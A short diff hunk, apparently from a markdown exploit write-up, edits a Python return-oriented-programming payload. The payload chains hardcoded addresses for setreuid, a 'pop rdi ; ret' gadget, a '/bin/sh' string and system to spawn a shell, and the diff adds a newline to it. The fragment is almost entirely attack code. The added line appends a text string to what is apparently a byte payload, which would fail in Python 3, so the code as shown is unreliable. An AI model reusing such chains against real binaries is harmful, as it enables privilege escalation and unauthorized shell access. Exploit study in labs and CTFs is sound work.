@@ -55,6 +55,7 @@ payload += p64(0x7ffff7d27370)   # setreuid
 payload += p64(0x7ffff7d0c08d)   # pop rdi ; ret
 payload += p64(0x7ffff7dcc42f)   # "/bin/sh"
 payload += p64(0x7ffff7c58750)   # system
+payload += "\n"
 sys.stdout.buffer.write(payload)
 ```
 
